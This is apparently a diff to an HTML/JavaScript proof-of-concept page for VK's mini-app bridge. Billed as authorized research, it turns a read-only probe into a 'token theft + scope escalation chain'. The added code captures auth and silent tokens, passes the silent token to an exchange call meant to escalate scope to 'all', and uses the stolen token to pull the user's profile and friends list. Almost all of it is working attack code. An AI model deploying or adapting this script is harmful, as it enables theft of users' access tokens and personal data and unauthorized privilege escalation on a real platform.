@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>VK Bridge Full PoC (read-only)</title>
+<title>VK Bridge Full PoC v3</title>
 <style>
   :root { color-scheme: dark; }
   body { margin:0; font-family:-apple-system,Roboto,sans-serif; background:#0f1115; color:#e6e9ef; padding:12px; font-size:12px; }
@@ -17,31 +17,31 @@
   .err { color:#ff8a8a; font-weight:700; }
   .wait { color:#d8c56a; }
   td.data { font-family:monospace; color:#cbd3e6; word-break:break-all; max-width:0; font-size:10px; }
-  #log { margin-top:8px; font-family:monospace; font-size:9px; white-space:pre-wrap; color:#5f6777; max-height:150px; overflow:auto; border-top:1px solid #222733; padding-top:6px; }
+  #log { margin-top:8px; font-family:monospace; font-size:9px; white-space:pre-wrap; color:#5f6777; max-height:200px; overflow:auto; border-top:1px solid #222733; padding-top:6px; }
   h2 { font-size:13px; margin:12px 0 4px; color:#9db2ff; }
 </style>
 </head>
 <body>
-  <h1>VK Bridge Full Scope PoC</h1>
-  <p class="sub">Authorized security research. Tests bridge methods that return data WITHOUT server API calls.</p>
-  <div class="banner">READ-ONLY. No data sent externally. No account modifications.</div>
+  <h1>VK Bridge Full PoC v3</h1>
+  <p class="sub">Authorized security research. Tests token theft + scope escalation chain.</p>
+  <div class="banner">READ-ONLY. No data sent externally.</div>
 
-  <h2>1. Local Data Methods (no server call)</h2>
+  <h2>1. Data Leak (no consent)</h2>
   <table>
-    <thead><tr><th>Bridge Method</th><th>Status</th><th>Response</th></tr></thead>
-    <tbody id="local"></tbody>
+    <thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+    <tbody id="data"></tbody>
   </table>
 
-  <h2>2. PII Methods (consent check?)</h2>
+  <h2>2. Token Chain</h2>
   <table>
-    <thead><tr><th>Bridge Method</th><th>Status</th><th>Response</th></tr></thead>
-    <tbody id="pii"></tbody>
-  </table>
-
-  <h2>3. Token Methods</h2>
-  <table>
-    <thead><tr><th>Bridge Method</th><th>Status</th><th>Response</th></tr></thead>
+    <thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
     <tbody id="tokens"></tbody>
+  </table>
+
+  <h2>3. API Validation</h2>
+  <table>
+    <thead><tr><th>API</th><th>Status</th><th>Response</th></tr></thead>
+    <tbody id="api"></tbody>
   </table>
 
   <div id="log"></div>
@@ -49,93 +49,159 @@
 <script src="https://unpkg.com/@vkontakte/vk-bridge/dist/browser.min.js"></script>
 <script>
 (function(){
-  var LOCAL_METHODS = [
-    { event:"VKWebAppGetConfig", params:{}, why:"GAID, device_id, VPN" },
-    { event:"VKWebAppGetClientVersion", params:{}, why:"version, install_referrer" },
-    { event:"VKWebAppGetLaunchParams", params:{}, why:"launch context, user_id" },
-    { event:"VKWebAppCheckAllowedScopes", params:{}, why:"permission state" }
-  ];
-  var PII_METHODS = [
-    { event:"VKWebAppGetUserInfo", params:{}, why:"name, bday, city, photo" },
-    { event:"VKWebAppGetPersonalCard", params:{type:["phone","email","address"]}, why:"phone+email+address NO CONSENT?" },
-    { event:"VKWebAppGetPhoneNumber", params:{}, why:"phone number" },
-    { event:"VKWebAppGetEmail", params:{}, why:"email address" }
-  ];
-  var TOKEN_METHODS = [
-    { event:"VKWebAppGetAuthToken", params:{app_id:54931744,scope:""}, why:"ACCESS TOKEN leak?" },
-    { event:"VKWebAppGetSilentToken", params:{}, why:"silent token + PII" }
-  ];
-
+  var APP_ID = 54931744;
   var logEl = document.getElementById("log");
   function log(s){ logEl.textContent += s + "\n"; logEl.scrollTop = logEl.scrollHeight; }
   function trunc(s, n){ s = String(s); return s.length > n ? s.slice(0,n) + "…(+"+(s.length-n)+")" : s; }
 
-  function addRows(containerId, methods){
-    var el = document.getElementById(containerId);
+  var DATA_METHODS = [
+    { event:"VKWebAppGetConfig", params:{}, why:"device_id, GAID" },
+    { event:"VKWebAppGetLaunchParams", params:{}, why:"user_id, sign" },
+    { event:"VKWebAppGetUserInfo", params:{}, why:"name, bday, photo" }
+  ];
+  var TOKEN_METHODS = [
+    { event:"VKWebAppGetAuthToken", params:{app_id:APP_ID,scope:""}, why:"STEP1: get auth token" },
+    { event:"VKWebAppGetSilentToken", params:{app_id:APP_ID}, why:"STEP2: get silent token" },
+    { event:"VKWebAppAuthByExchangeToken", params:{exchange_token:"PLACEHOLDER"}, why:"STEP3: escalate scope=all" }
+  ];
+
+  function addRows(id, methods){
+    var el = document.getElementById(id);
     methods.forEach(function(x){
       var tr = document.createElement("tr");
-      var id = x.event.replace(/[^a-zA-Z]/g,"");
-      tr.innerHTML = '<td>'+x.event+'<div class="sub" style="margin:0">'+x.why+'</div></td>'+
-                     '<td id="st_'+id+'" class="wait">…</td>'+
-                     '<td class="data" id="dt_'+id+'"></td>';
+      var rid = (x.event||x.api||"").replace(/[^a-zA-Z0-9]/g,"");
+      tr.innerHTML = '<td>'+(x.event||x.api)+'<div class="sub" style="margin:0">'+x.why+'</div></td><td id="st_'+rid+'" class="wait">…</td><td class="data" id="dt_'+rid+'"></td>';
       el.appendChild(tr);
     });
   }
-  addRows("local", LOCAL_METHODS);
-  addRows("pii", PII_METHODS);
+  addRows("data", DATA_METHODS);
   addRows("tokens", TOKEN_METHODS);
 
-  function setResult(event, ok, payload){
-    var id = event.replace(/[^a-zA-Z]/g,"");
-    var st = document.getElementById("st_"+id);
-    var dt = document.getElementById("dt_"+id);
+  function setResult(rid, ok, payload){
+    var st = document.getElementById("st_"+rid);
+    var dt = document.getElementById("dt_"+rid);
     if(!st) return;
     st.textContent = ok ? "OK" : "ERR";
     st.className = ok ? "ok" : "err";
-    dt.textContent = trunc(typeof payload === "string" ? payload : JSON.stringify(payload), 500);
+    dt.textContent = trunc(typeof payload === "string" ? payload : JSON.stringify(payload), 600);
   }
 
   var bridge = window.vkBridge;
+  var capturedAuthToken = null;
+  var capturedSilentToken = null;
 
   if (bridge && bridge.subscribe){
     bridge.subscribe(function(e){
       var ev = (e && e.detail) ? e.detail : e;
       if(!ev || !ev.type) return;
-      log("EVT " + ev.type + " " + trunc(JSON.stringify(ev.data||{}), 200));
+      log("EVT " + ev.type + " " + trunc(JSON.stringify(ev.data||{}), 400));
 
-      var allMethods = LOCAL_METHODS.concat(PII_METHODS).concat(TOKEN_METHODS);
-      allMethods.forEach(function(m){
-        var successType = m.event + "Result";
-        var failType = m.event + "Failed";
-        if (ev.type === successType) setResult(m.event, true, ev.data);
-        if (ev.type === failType) setResult(m.event, false, ev.data);
+      DATA_METHODS.forEach(function(m){
+        var rid = m.event.replace(/[^a-zA-Z0-9]/g,"");
+        if (ev.type === m.event + "Result") setResult(rid, true, ev.data);
+        if (ev.type === m.event + "Failed") setResult(rid, false, ev.data);
       });
+
+      if (ev.type === "VKWebAppGetAuthTokenResult" && ev.data) {
+        setResult("VKWebAppGetAuthToken", true, ev.data);
+        if (ev.data.access_token) {
+          capturedAuthToken = ev.data.access_token;
+          log("AUTH_TOKEN CAPTURED: " + trunc(ev.data.access_token, 80));
+          testAPI(ev.data.access_token);
+        }
+      }
+      if (ev.type === "VKWebAppGetAuthTokenFailed") setResult("VKWebAppGetAuthToken", false, ev.data);
+
+      if (ev.type === "VKWebAppGetSilentTokenResult" && ev.data) {
+        setResult("VKWebAppGetSilentToken", true, ev.data);
+        var tokens = ev.data.tokens || ev.data;
+        log("SILENT_TOKEN DATA: " + trunc(JSON.stringify(tokens), 300));
+        if (tokens && tokens.length > 0 && tokens[0].token) {
+          capturedSilentToken = tokens[0].token;
+          log("SILENT_TOKEN CAPTURED: " + trunc(tokens[0].token, 80));
+          attemptExchange(tokens[0].token);
+        } else if (tokens.token) {
+          capturedSilentToken = tokens.token;
+          log("SILENT_TOKEN CAPTURED: " + trunc(tokens.token, 80));
+          attemptExchange(tokens.token);
+        }
+      }
+      if (ev.type === "VKWebAppGetSilentTokenFailed") setResult("VKWebAppGetSilentToken", false, ev.data);
+
+      if (ev.type === "VKWebAppAuthByExchangeTokenResult" && ev.data) {
+        setResult("VKWebAppAuthByExchangeToken", true, ev.data);
+        log("EXCHANGE SUCCESS: " + trunc(JSON.stringify(ev.data), 400));
+      }
+      if (ev.type === "VKWebAppAuthByExchangeTokenFailed") setResult("VKWebAppAuthByExchangeToken", false, ev.data);
+    });
+  }
+
+  function attemptExchange(token) {
+    log("ATTEMPTING EXCHANGE: token=" + trunc(token, 40));
+    if (bridge && bridge.send) {
+      bridge.send("VKWebAppAuthByExchangeToken", {
+        exchange_token: token,
+        request_id: "poc_exchange_1"
+      }).then(function(r){
+        setResult("VKWebAppAuthByExchangeToken", true, r);
+        log("EXCHANGE_OK: " + JSON.stringify(r));
+      }).catch(function(err){
+        setResult("VKWebAppAuthByExchangeToken", false, err);
+        log("EXCHANGE_ERR: " + JSON.stringify(err));
+      });
+    }
+    if (window.AndroidBridge && window.AndroidBridge.VKWebAppAuthByExchangeToken) {
+      try {
+        window.AndroidBridge.VKWebAppAuthByExchangeToken(JSON.stringify({
+          exchange_token: token,
+          request_id: "poc_exchange_raw"
+        }));
+        log("EXCHANGE_SENT(raw)");
+      } catch(err) { log("EXCHANGE_RAW_ERR: " + err); }
+    }
+  }
+
+  function testAPI(token) {
+    var methods = [
+      { api:"users.get", params:{fields:"bdate,city,photo_200"}, why:"profile" },
+      { api:"account.getProfileInfo", params:{}, why:"full profile" },
+      { api:"friends.get", params:{count:3}, why:"friends" }
+    ];
+    addRows("api", methods);
+    methods.forEach(function(m, i){
+      setTimeout(function(){
+        var rid = m.api.replace(/[^a-zA-Z0-9]/g,"");
+        log("API " + m.api);
+        if (bridge && bridge.send) {
+          bridge.send("VKWebAppCallAPIMethod", {
+            method: m.api,
+            params: Object.assign({}, m.params, {v:"5.199", access_token: token})
+          }).then(function(r){ setResult(rid, true, r); })
+            .catch(function(err){ setResult(rid, false, err); });
+        }
+      }, i * 500);
     });
   }
 
   function fire(){
     try { bridge && bridge.send && bridge.send("VKWebAppInit", {}); } catch(e){}
 
-    var allMethods = LOCAL_METHODS.concat(PII_METHODS).concat(TOKEN_METHODS);
+    var all = DATA_METHODS.concat([TOKEN_METHODS[0], TOKEN_METHODS[1]]);
     var i = 0;
     (function next(){
-      if (i >= allMethods.length) return;
-      var m = allMethods[i++];
+      if (i >= all.length) return;
+      var m = all[i++];
+      var rid = m.event.replace(/[^a-zA-Z0-9]/g,"");
       log("SEND " + m.event);
-
       if (window.AndroidBridge && window.AndroidBridge[m.event]){
-        try {
-          window.AndroidBridge[m.event](JSON.stringify(m.params));
-          log("SENT(raw) " + m.event);
-        } catch(err){ log("raw err " + m.event + ": " + err); }
+        try { window.AndroidBridge[m.event](JSON.stringify(m.params)); } catch(err){ log("raw err: " + err); }
       }
-
       if (bridge && bridge.send){
         bridge.send(m.event, m.params)
-          .then(function(r){ setResult(m.event, true, r); })
-          .catch(function(err){ setResult(m.event, false, err); });
+          .then(function(r){ setResult(rid, true, r); })
+          .catch(function(err){ setResult(rid, false, err); });
       }
-      setTimeout(next, 500);
+      setTimeout(next, 600);
     })();
   }
 
